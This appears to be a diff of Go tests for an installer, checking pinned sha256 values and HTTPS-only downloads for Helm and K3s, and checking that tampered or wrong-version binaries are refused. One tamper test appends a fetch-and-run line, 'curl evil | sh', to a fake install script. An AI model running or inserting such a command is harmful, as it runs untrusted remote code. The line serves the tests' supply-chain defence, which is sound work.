@@ -477,15 +477,8 @@ f=helm-$HELM_VERSION-linux-$arch.tar.gz
 mkdir -p "$TEST_DIR/dl/linux-$arch"
 printf '#!/bin/sh\necho %s+gpinned\n' "$HELM_VERSION" > "$TEST_DIR/dl/linux-$arch/helm"; chmod 755 "$TEST_DIR/dl/linux-$arch/helm"
 tar -czf "$TEST_DIR/dl/$f" -C "$TEST_DIR/dl" "linux-$arch/helm"
-( cd "$TEST_DIR/dl" && sha256sum "$f" > "$f.sha256sum" )
-cat > "$TEST_DIR/bin/curl" <<'SH'
-#!/bin/sh
-url=; out=
-while [ $# -gt 0 ]; do case "$1" in -o) out=$2; shift ;; -*) ;; *) url=$1 ;; esac; shift; done
-echo "curl $url" >> "$STUB_LOG"
-cp "$TEST_DIR/dl/${url##*/}" "$out"
-SH
-chmod 755 "$TEST_DIR/bin/curl"
+printf -v "HELM_SHA256_$arch" '%s' "$(sha256sum < "$TEST_DIR/dl/$f" | cut -d' ' -f1)"
+`+curlServeStub+`
 install_helm
 "$HELM" version --short
 operator_untouched
@@ -500,39 +493,232 @@ install_helm && echo "second run ok"
 		if regexp.MustCompile(`state: \S`).MatchString(r.out) {
 			t.Errorf("the download left files in STATE_DIR\n%s", r.out)
 		}
-		if n := strings.Count(r.calls, "curl https://get.helm.sh/"); n != 2 {
-			t.Errorf("%d downloads, want 2 (archive and checksum, first run only)\n%s", n, r.calls)
+		// #186: one download (the archive), checked against the pinned
+		// sha256 instead of a .sha256sum from the same server, over HTTPS
+		// only (also after redirects) with TLS 1.2 or later.
+		if n := strings.Count(r.calls, "curl https://get.helm.sh/"); n != 1 {
+			t.Errorf("%d downloads, want 1 (the archive, first run only)\n%s", n, r.calls)
+		}
+		for _, w := range []string{"--proto =https", "--proto-redir =https", "--tlsv1.2"} {
+			if !strings.Contains(r.calls, w) {
+				t.Errorf("curl was called without %s\n%s", w, r.calls)
+			}
 		}
 	})
 	t.Run("a bad checksum installs nothing", func(t *testing.T) {
+		// #186: the server's own .sha256sum matches the bad archive, but
+		// only the pinned sha256 counts.
 		r, _ := runSourced(t, "", privateHelmPrelude+`BUNDLE=""
-cat > "$TEST_DIR/bin/curl" <<'SH'
-#!/bin/sh
-url=; out=
-while [ $# -gt 0 ]; do case "$1" in -o) out=$2; shift ;; -*) ;; *) url=$1 ;; esac; shift; done
-case "$url" in
-  *.sha256sum) echo "0000000000000000000000000000000000000000000000000000000000000000  ${url##*/}" | sed 's/.sha256sum$//' > "$out" ;;
-  *) echo junk > "$out" ;;
-esac
-SH
-chmod 755 "$TEST_DIR/bin/curl"
+arch=amd64; [[ "$(uname -m)" == aarch64 ]] && arch=arm64
+f=helm-$HELM_VERSION-linux-$arch.tar.gz
+mkdir -p "$TEST_DIR/dl"
+echo junk > "$TEST_DIR/dl/$f"
+( cd "$TEST_DIR/dl" && sha256sum "$f" > "$f.sha256sum" )
+`+curlServeStub+`
+( install_helm ) && echo "installed" || echo "refused"
+echo "state: $(ls "$STATE_DIR" | tr '\n' ' ')"
+[[ -e "$HELM" ]] && echo "private helm present" || echo "no private helm"
+operator_untouched
+`)
+		for _, w := range []string{"checksum mismatch", "does not match its pinned sha256", "refused", "no private helm", "operator helm untouched"} {
+			if !strings.Contains(r.out, w) {
+				t.Errorf("output lacks %q\n%s", w, r.out)
+			}
+		}
+		if regexp.MustCompile(`state: \S`).MatchString(r.out) {
+			t.Errorf("the refused download left files in STATE_DIR\n%s", r.out)
+		}
+		if strings.Contains(r.calls, ".sha256sum") {
+			t.Errorf("the installer fetched the server's checksum file\n%s", r.calls)
+		}
+	})
+	t.Run("the bundle's Helm of another version is refused", func(t *testing.T) {
+		// #186 (ADR-0058 decision 14, one tested version): the bundle path
+		// checks the version, not only the bytes.
+		r, _ := runSourced(t, "", privateHelmPrelude+`BUNDLE=1
+HERE=$TEST_DIR/bundle
+mkdir -p "$HERE/bin"
+printf '#!/bin/sh\necho v3.18.6+gother\n' > "$HERE/bin/helm"; chmod 755 "$HERE/bin/helm"
 ( install_helm ) && echo "installed" || echo "refused"
 [[ -e "$HELM" ]] && echo "private helm present" || echo "no private helm"
 operator_untouched
 `)
-		for _, w := range []string{"checksum mismatch", "refused", "no private helm", "operator helm untouched"} {
+		for _, w := range []string{"the bundle's Helm is v3.18.6+gother, not v3.19.0", "refused", "no private helm", "operator helm untouched"} {
 			if !strings.Contains(r.out, w) {
 				t.Errorf("output lacks %q\n%s", w, r.out)
 			}
 		}
 	})
-	t.Run("the removal uses the installer's Helm, else the PATH's", func(t *testing.T) {
-		r, _ := runSourced(t, "", privateHelmPrelude+`echo "before: $(uninstall_helm)"
+	t.Run("the removal uses the installer's Helm, else the bundle's, else the PATH's", func(t *testing.T) {
+		r, _ := runSourced(t, "", privateHelmPrelude+`BUNDLE=""
+echo "checkout: $(uninstall_helm)"
+BUNDLE=1
+HERE=$TEST_DIR/bundle
+mkdir -p "$HERE/bin"; printf '#!/bin/sh\n' > "$HERE/bin/helm"; chmod 755 "$HERE/bin/helm"
+echo "bundle: $(uninstall_helm)"
 mkdir -p "$HELM_DIR"; printf '#!/bin/sh\n' > "$HELM"; chmod 755 "$HELM"
-echo "after: $(uninstall_helm)"
+echo "private: $(uninstall_helm)"
 `)
-		if !regexp.MustCompile(`before: \S+/bin/helm\n`).MatchString(r.out) || !regexp.MustCompile(`after: \S+/lib/zeroray/helm\n`).MatchString(r.out) {
-			t.Errorf("uninstall_helm picked the wrong Helm\n%s", r.out)
+		for _, re := range []string{`checkout: \S+/bin/helm\n`, `bundle: \S+/bundle/bin/helm\n`, `private: \S+/lib/zeroray/helm\n`} {
+			if !regexp.MustCompile(re).MatchString(r.out) {
+				t.Errorf("uninstall_helm picked the wrong Helm (want %s)\n%s", re, r.out)
+			}
+		}
+	})
+}
+
+// curlServeStub replaces curl with a stub that serves the file named by the
+// last path segment of the URL from $TEST_DIR/dl (failing when it is
+// missing) and logs the URL and the options.
+const curlServeStub = `cat > "$TEST_DIR/bin/curl" <<'SH'
+#!/bin/sh
+url=; out=; args="$*"
+while [ $# -gt 0 ]; do case "$1" in -o|--retry|--max-time|--proto|--proto-redir) [ "$1" = -o ] && out=$2; shift ;; -*) ;; *) url=$1 ;; esac; shift; done
+echo "curl $url" >> "$STUB_LOG"
+echo "curl-args $args" >> "$STUB_LOG"
+f="$TEST_DIR/dl/${url##*/}"
+[ -f "$f" ] || exit 22
+cp "$f" "$out"
+SH
+chmod 755 "$TEST_DIR/bin/curl"`
+
+// TestSingleNodePinnedHelm_NFR_OPS_01 (#186): install.sh and build-bundle.sh
+// pin the same Helm version and the same sha256 per architecture, and
+// neither falls back to a checksum file from get.helm.sh.
+func TestSingleNodePinnedHelm_NFR_OPS_01(t *testing.T) {
+	root := repoRoot(t)
+	pins := map[string]map[string]string{}
+	for _, f := range []string{"install.sh", "build-bundle.sh"} {
+		b, err := os.ReadFile(filepath.Join(root, "deploy/single-node", f))
+		if err != nil {
+			t.Fatal(err)
+		}
+		text := string(b)
+		pins[f] = map[string]string{}
+		for _, name := range []string{"HELM_VERSION", "HELM_SHA256_amd64", "HELM_SHA256_arm64"} {
+			m := regexp.MustCompile(`(?m)^` + name + `=(\S+)$`).FindStringSubmatch(text)
+			if m == nil {
+				t.Errorf("%s: %s is not pinned", f, name)
+				continue
+			}
+			pins[f][name] = m[1]
+			if strings.HasPrefix(name, "HELM_SHA256_") && !regexp.MustCompile(`^[0-9a-f]{64}$`).MatchString(m[1]) {
+				t.Errorf("%s: %s=%s is not a sha256", f, name, m[1])
+			}
+		}
+		if strings.Contains(text, "$f.sha256sum") {
+			t.Errorf("%s still checks Helm against a checksum file", f)
+		}
+		for _, line := range strings.Split(text, "\n") {
+			if strings.Contains(line, "curl ") && strings.Contains(line, "get.helm.sh") && !strings.Contains(line, "--proto '=https'") {
+				t.Errorf("%s: Helm download without --proto '=https': %s", f, strings.TrimSpace(line))
+			}
+		}
+	}
+	for name, v := range pins["install.sh"] {
+		if pins["build-bundle.sh"][name] != v {
+			t.Errorf("%s differs: install.sh %s, build-bundle.sh %s", name, v, pins["build-bundle.sh"][name])
+		}
+	}
+}
+
+// k3sDownloadPrelude serves a fake K3s install script and binary for this
+// host's architecture from $TEST_DIR/dl and pins their sums, unless
+// NO_PIN is set; the binary goes to $K3S_BINARY.
+const k3sDownloadPrelude = `arch=$(host_arch); asset=k3s; [[ "$arch" == arm64 ]] && asset=k3s-arm64
+mkdir -p "$TEST_DIR/dl"
+printf '#!/bin/sh\necho fake k3s installer\n' > "$TEST_DIR/dl/install.sh"
+printf '#!/bin/sh\necho fake k3s\n' > "$TEST_DIR/dl/$asset"
+if [[ -z "${NO_PIN:-}" ]]; then
+  K3S_INSTALL_SH_SHA256=$(sha256sum < "$TEST_DIR/dl/install.sh" | cut -d' ' -f1)
+  printf -v "K3S_SHA256_$arch" '%s' "$(sha256sum < "$TEST_DIR/dl/$asset" | cut -d' ' -f1)"
+fi
+K3S_BINARY=$TEST_DIR/usr-local-bin/k3s
+` + curlServeStub + `
+`
+
+// TestSingleNodePinnedK3s_NFR_OPS_01 (#186): the K3s install script and
+// binary are downloaded over HTTPS only and checked against pinned sha256
+// values before anything runs or is placed; another K3S_VERSION without
+// pins is refused before any download.
+func TestSingleNodePinnedK3s_NFR_OPS_01(t *testing.T) {
+	if _, err := exec.LookPath("sha256sum"); err != nil {
+		t.Skip("sha256sum not found")
+	}
+	t.Run("the pinned release", func(t *testing.T) {
+		r, _ := runSourced(t, "", k3sDownloadPrelude+`download_k3s && echo "downloaded"
+"$K3S_BINARY"
+[[ -f "$STATE_DIR/k3s-install.sh" ]] && echo "install script kept for the installer"
+[[ -e "$STATE_DIR/k3s.download" ]] && echo "download left behind" || echo "no leftovers"
+`)
+		for _, w := range []string{"downloaded", "fake k3s", "install script kept for the installer", "no leftovers"} {
+			if !strings.Contains(r.out, w) {
+				t.Errorf("output lacks %q\n%s", w, r.out)
+			}
+		}
+		for _, w := range []string{"curl https://raw.githubusercontent.com/k3s-io/k3s/v1.31.5%2Bk3s1/install.sh",
+			"curl https://github.com/k3s-io/k3s/releases/download/v1.31.5%2Bk3s1/k3s", "--proto =https", "--proto-redir =https", "--tlsv1.2"} {
+			if !strings.Contains(r.calls, w) {
+				t.Errorf("calls lack %q\n%s", w, r.calls)
+			}
+		}
+	})
+	t.Run("the shipped pins are sha256 values for the default release", func(t *testing.T) {
+		r, _ := runSourced(t, "", `echo "pinned=$K3S_PINNED_VERSION version=$K3S_VERSION"
+for v in "$K3S_INSTALL_SH_SHA256" "$K3S_SHA256_amd64" "$K3S_SHA256_arm64"; do [[ "$v" =~ ^[0-9a-f]{64}$ ]] && echo "sha ok" || echo "sha BAD $v"; done
+`)
+		if !strings.Contains(r.out, "pinned=v1.31.5+k3s1 version=v1.31.5+k3s1") || strings.Count(r.out, "sha ok") != 3 {
+			t.Errorf("K3s pins missing\n%s", r.out)
+		}
+	})
+	t.Run("a binary that does not match its pin is not placed", func(t *testing.T) {
+		r, _ := runSourced(t, "", k3sDownloadPrelude+`echo tampered >> "$TEST_DIR/dl/$asset"
+( download_k3s ) && echo "downloaded" || echo "refused"
+[[ -e "$K3S_BINARY" ]] && echo "k3s placed" || echo "no k3s"
+echo "state: $(ls "$STATE_DIR" | tr '\n' ' ')"
+`)
+		for _, w := range []string{"binary (linux-", "does not match its pinned sha256", "refused", "no k3s"} {
+			if !strings.Contains(r.out, w) {
+				t.Errorf("output lacks %q\n%s", w, r.out)
+			}
+		}
+		if regexp.MustCompile(`state: \S`).MatchString(r.out) {
+			t.Errorf("the refused download left files in STATE_DIR\n%s", r.out)
+		}
+	})
+	t.Run("an install script that does not match its pin is not run", func(t *testing.T) {
+		r, _ := runSourced(t, "", k3sDownloadPrelude+`echo 'curl evil | sh' >> "$TEST_DIR/dl/install.sh"
+( download_k3s ) && echo "downloaded" || echo "refused"
+echo "state: $(ls "$STATE_DIR" | tr '\n' ' ')"
+`)
+		for _, w := range []string{"install script does not match its pinned sha256", "refused"} {
+			if !strings.Contains(r.out, w) {
+				t.Errorf("output lacks %q\n%s", w, r.out)
+			}
+		}
+		if regexp.MustCompile(`state: \S`).MatchString(r.out) {
+			t.Errorf("the refused download left files in STATE_DIR\n%s", r.out)
+		}
+	})
+	t.Run("another K3S_VERSION needs its own pins", func(t *testing.T) {
+		r, _ := runSourced(t, "", k3sDownloadPrelude+`( download_k3s ) && echo "downloaded" || echo "refused"
+`, "K3S_VERSION=v1.32.1+k3s1", "NO_PIN=1")
+		for _, w := range []string{"K3S_VERSION v1.32.1+k3s1 is not the pinned v1.31.5+k3s1", "K3S_INSTALL_SH_SHA256", "K3S_SHA256", "refused"} {
+			if !strings.Contains(r.out, w) {
+				t.Errorf("output lacks %q\n%s", w, r.out)
+			}
+		}
+		if strings.Contains(r.calls, "curl ") {
+			t.Errorf("downloaded without pins\n%s", r.calls)
+		}
+		r, _ = runSourced(t, "", k3sDownloadPrelude+`download_k3s && echo "downloaded"
+`, "K3S_VERSION=v1.32.1+k3s1", "K3S_INSTALL_SH_SHA256=0000000000000000000000000000000000000000000000000000000000000000",
+			"K3S_SHA256=0000000000000000000000000000000000000000000000000000000000000000", "NO_PIN=1")
+		if !strings.Contains(r.out, "install script does not match its pinned sha256") || strings.Contains(r.out, "\ndownloaded") {
+			t.Errorf("operator pins for another version were not enforced\n%s", r.out)
+		}
+		if !strings.Contains(r.calls, "v1.32.1%2Bk3s1/install.sh") {
+			t.Errorf("the operator's K3S_VERSION was not downloaded\n%s", r.calls)
 		}
 	})
 }
@@ -591,6 +777,99 @@ uninstall_host
 			if !strings.Contains(r.out, w) {
 				t.Errorf("output lacks %q\n%s", w, r.out)
 			}
+		}
+	})
+}
+
+// buildFakeHelm compiles a linux binary for goarch that prints version, so
+// that build-bundle.sh can read its ELF header and run it.
+func buildFakeHelm(t *testing.T, goarch, version string) string {
+	t.Helper()
+	dir := t.TempDir()
+	src := filepath.Join(dir, "main.go")
+	if err := os.WriteFile(src, []byte("package main\n\nimport \"fmt\"\n\nvar version string\n\nfunc main() { fmt.Println(version) }\n"), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	out := filepath.Join(dir, "linux-"+goarch, "helm")
+	cmd := exec.Command("go", "build", "-o", out, "-ldflags", "-X main.version="+version, src)
+	cmd.Dir = dir
+	cmd.Env = append(os.Environ(), "GOOS=linux", "GOARCH="+goarch, "CGO_ENABLED=0", "GOFLAGS=", "GOWORK=off")
+	if b, err := cmd.CombinedOutput(); err != nil {
+		t.Fatalf("go build: %v\n%s", err, b)
+	}
+	return out
+}
+
+// TestBundleRefusesOtherHelm_NFR_OPS_01 (#186, ADR-0058 decision 14): a
+// HELM_BIN of another version or architecture stops build-bundle.sh before
+// any image is pulled; the pinned version passes the check.
+func TestBundleRefusesOtherHelm_NFR_OPS_01(t *testing.T) {
+	if runtime.GOOS != "linux" || (runtime.GOARCH != "amd64" && runtime.GOARCH != "arm64") {
+		t.Skip("needs a linux amd64 or arm64 host to run the fake Helm")
+	}
+	for _, tool := range []string{"bash", "go", "git", "python3", "tar", "od"} {
+		if _, err := exec.LookPath(tool); err != nil {
+			t.Skip(tool + " not found")
+		}
+	}
+	root := repoRoot(t)
+	other := map[string]string{"amd64": "arm64", "arm64": "amd64"}[runtime.GOARCH]
+	stubs := t.TempDir()
+	// crane records that it ran and fails, which ends the build right after
+	// the Helm check.
+	if err := os.WriteFile(filepath.Join(stubs, "crane"), []byte("#!/bin/sh\necho \"crane $*\" >> \"$STUB_LOG\"\nexit 1\n"), 0o755); err != nil {
+		t.Fatal(err)
+	}
+	run := func(t *testing.T, helmBin string) (string, string) {
+		t.Helper()
+		dir := t.TempDir()
+		stubLog := filepath.Join(dir, "calls.log")
+		cmd := exec.Command("bash", filepath.Join(root, "deploy/single-node/build-bundle.sh"), "v0.0.0-test", runtime.GOARCH)
+		cmd.Env = append(os.Environ(), "PATH="+stubs+string(os.PathListSeparator)+os.Getenv("PATH"), "HELM_BIN="+helmBin,
+			"OUT="+filepath.Join(dir, "out"), "TMPDIR="+dir, "STUB_LOG="+stubLog, "REGISTRY_TOKEN_FILE=")
+		out, err := cmd.CombinedOutput()
+		t.Logf("HELM_BIN=%s: %v\n%s", helmBin, err, out)
+		if err == nil {
+			t.Fatal("build-bundle.sh succeeded with a failing crane")
+		}
+		calls, _ := os.ReadFile(stubLog)
+		return string(out), string(calls)
+	}
+	t.Run("another version", func(t *testing.T) {
+		out, calls := run(t, buildFakeHelm(t, runtime.GOARCH, "v3.18.6+gother"))
+		if !strings.Contains(out, "is Helm v3.18.6+gother, not v3.19.0") {
+			t.Errorf("not refused for its version\n%s", out)
+		}
+		if calls != "" {
+			t.Errorf("images were pulled before the Helm check\n%s", calls)
+		}
+	})
+	t.Run("another architecture", func(t *testing.T) {
+		out, calls := run(t, buildFakeHelm(t, other, "v3.19.0+gtest"))
+		if !strings.Contains(out, "is a linux-"+other+" binary, not linux-"+runtime.GOARCH) {
+			t.Errorf("not refused for its architecture\n%s", out)
+		}
+		if calls != "" {
+			t.Errorf("images were pulled before the Helm check\n%s", calls)
+		}
+	})
+	t.Run("not a binary", func(t *testing.T) {
+		script := filepath.Join(t.TempDir(), "helm")
+		if err := os.WriteFile(script, []byte("#!/bin/sh\necho v3.19.0+gscript\n"), 0o755); err != nil {
+			t.Fatal(err)
+		}
+		out, calls := run(t, script)
+		if !strings.Contains(out, "is not a linux amd64 or arm64 binary") || calls != "" {
+			t.Errorf("a script passed as HELM_BIN\n%s\n%s", out, calls)
+		}
+	})
+	t.Run("the pinned version passes", func(t *testing.T) {
+		out, calls := run(t, buildFakeHelm(t, runtime.GOARCH, "v3.19.0+gtest"))
+		if strings.Contains(out, "HELM_BIN") {
+			t.Errorf("the pinned Helm was refused\n%s", out)
+		}
+		if !strings.Contains(calls, "crane digest") {
+			t.Errorf("the build did not go on to the images\n%s\n%s", out, calls)
 		}
 	})
 }
